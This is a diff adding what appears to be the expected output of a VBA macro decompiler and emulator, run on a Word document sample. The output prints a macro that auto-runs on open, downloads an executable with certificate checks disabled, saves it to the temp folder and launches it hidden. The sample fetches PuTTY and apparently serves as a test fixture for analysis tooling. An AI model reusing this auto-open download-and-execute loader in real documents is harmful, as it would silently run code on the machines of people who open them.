@@ -1,0 +1,56 @@
+PCODE:project                                    , Decode          , project=1 source=word/vbaProject.bin
+PCODE:ThisDocument                              , Decode          , compiled_size=2951, body_size=726, lines=36, instructions=76
+PCODE:ThisDocument:DownloadAndExecute:0         , Decompiled      , Sub DownloadAndExecute
+PCODE:ThisDocument:DownloadAndExecute:1         , Declaration     , myURL As String
+PCODE:ThisDocument:DownloadAndExecute:2         , Declaration     , downloadPath As String
+PCODE:ThisDocument:DownloadAndExecute:3         , Declaration     , WinHttpReq As Object
+PCODE:ThisDocument:DownloadAndExecute:3         , Declaration     , oStream As Object
+PCODE:ThisDocument:DownloadAndExecute:4         , Declaration     , result As Integer
+PCODE:ThisDocument:DownloadAndExecute:6         , Decompiled      , myURL = "https://the.earth.li/~sgtatham/putty/latest/w32/putty.exe"
+PCODE:ThisDocument:DownloadAndExecute:7         , Decompiled      , downloadPath = (Environ("TMP") + "\\test222.exe")
+PCODE:ThisDocument:DownloadAndExecute:9         , Decompiled      , WinHttpReq = CreateObject("MSXML2.ServerXMLHTTP")
+PCODE:ThisDocument:DownloadAndExecute:10        , Decompiled      , WinHttpReq.setOption(2) = 13056
+PCODE:ThisDocument:DownloadAndExecute:10        , Decompiled      , comment " Ignore cert errors"
+PCODE:ThisDocument:DownloadAndExecute:11        , Decompiled      , WinHttpReq.Open("GET", myURL, false)
+PCODE:ThisDocument:DownloadAndExecute:11        , Decompiled      , comment ", \"username\", \"password\""
+PCODE:ThisDocument:DownloadAndExecute:12        , Decompiled      , WinHttpReq.setRequestHeader("User-Agent", "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.0)")
+PCODE:ThisDocument:DownloadAndExecute:13        , Decompiled      , WinHttpReq.Send
+PCODE:ThisDocument:DownloadAndExecute:15        , Decompiled      , If (WinHttpReq.Status = 200) Then
+PCODE:ThisDocument:DownloadAndExecute:16        , Decompiled      , oStream = CreateObject("ADODB.Stream")
+PCODE:ThisDocument:DownloadAndExecute:17        , Decompiled      , oStream.Open
+PCODE:ThisDocument:DownloadAndExecute:18        , Decompiled      , oStream.Type = 1
+PCODE:ThisDocument:DownloadAndExecute:19        , Decompiled      , oStream.Write(WinHttpReq.ResponseBody)
+PCODE:ThisDocument:DownloadAndExecute:20        , Decompiled      , oStream.SaveToFile(downloadPath, 2)
+PCODE:ThisDocument:DownloadAndExecute:20        , Decompiled      , comment " 1 = no overwrite, 2 = overwrite (will not work with file attrs)"
+PCODE:ThisDocument:DownloadAndExecute:21        , Decompiled      , oStream.Close
+PCODE:ThisDocument:DownloadAndExecute:22        , Decompiled      , CreateObject("WScript.Shell").Run(downloadPath, 0)
+PCODE:ThisDocument:DownloadAndExecute:23        , Decompiled      , End If
+PCODE:ThisDocument:DownloadAndExecute:25        , Decompiled      , End Sub
+PCODE:ThisDocument:AutoOpen:28                  , Decompiled      , Sub AutoOpen
+PCODE:ThisDocument:AutoOpen:29                  , Decompiled      , DownloadAndExecute()
+PCODE:ThisDocument:AutoOpen:30                  , Decompiled      , End Sub
+PCODE:ThisDocument:Workbook_Open:31             , Decompiled      , Sub Workbook_Open
+PCODE:ThisDocument:Workbook_Open:32             , Decompiled      , DownloadAndExecute()
+PCODE:ThisDocument:Workbook_Open:33             , Decompiled      , End Sub
+PCODE:ThisDocument:DownloadAndExecute:7          , EnvEmulation      , Environ("TMP") -> "C:\\Users\\Public\\Temp"
+PCODE:ThisDocument:DownloadAndExecute:9          , FullEvaluation    , WinHttpReq -> CreateObject("MSXML2.ServerXMLHTTP")
+PCODE:ThisDocument:DownloadAndExecute:11         , StringValue       , myURL -> "https://the.earth.li/~sgtatham/putty/latest/w32/putty.exe"
+PCODE:ThisDocument:DownloadAndExecute:11         , HostAction        , WinHttpReq[MSXML2.ServerXMLHTTP].Open("GET", "https://the.earth.li/~sgtatham/putty/latest/w32/putty.exe", 0)
+PCODE:ThisDocument:DownloadAndExecute:12         , HostAction        , WinHttpReq[MSXML2.ServerXMLHTTP].setRequestHeader("User-Agent", "Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.0)")
+PCODE:ThisDocument:DownloadAndExecute:13         , HostAction        , WinHttpReq[MSXML2.ServerXMLHTTP].Send
+PCODE:ThisDocument:DownloadAndExecute:16         , FullEvaluation    , oStream -> CreateObject("ADODB.Stream")
+PCODE:ThisDocument:DownloadAndExecute:17         , HostAction        , oStream[ADODB.Stream].Open
+PCODE:ThisDocument:DownloadAndExecute:19         , HostAction        , oStream[ADODB.Stream].Write(WinHttpReq.ResponseBody)
+PCODE:ThisDocument:DownloadAndExecute:20         , StringValue       , downloadPath -> "C:\\Users\\Public\\Temp\\test222.exe"
+PCODE:ThisDocument:DownloadAndExecute:20         , HostAction        , oStream[ADODB.Stream].SaveToFile("C:\\Users\\Public\\Temp\\test222.exe", 2)
+PCODE:ThisDocument:DownloadAndExecute:21         , HostAction        , oStream[ADODB.Stream].Close
+PCODE:ThisDocument:DownloadAndExecute:22         , HostAction        , CreateObject("WScript.Shell").Run("C:\\Users\\Public\\Temp\\test222.exe", 0)
+PCODE:ThisDocument:AutoOpen:29                   , CallEvaluation    , DownloadAndExecute()
+PCODE:ThisDocument:Workbook_Open:32              , CallEvaluation    , DownloadAndExecute()
+PCODE:NewMacros                                 , Decode          , compiled_size=992, body_size=86, lines=7, instructions=6
+PCODE:NewMacros:AutoOpen:0                      , Decompiled      , Sub AutoOpen
+PCODE:NewMacros:AutoOpen:1                      , Decompiled      , comment ""
+PCODE:NewMacros:AutoOpen:2                      , Decompiled      , comment " Document_Open Macro"
+PCODE:NewMacros:AutoOpen:3                      , Decompiled      , comment ""
+PCODE:NewMacros:AutoOpen:4                      , Decompiled      , comment ""
+PCODE:NewMacros:AutoOpen:6                      , Decompiled      , End Sub
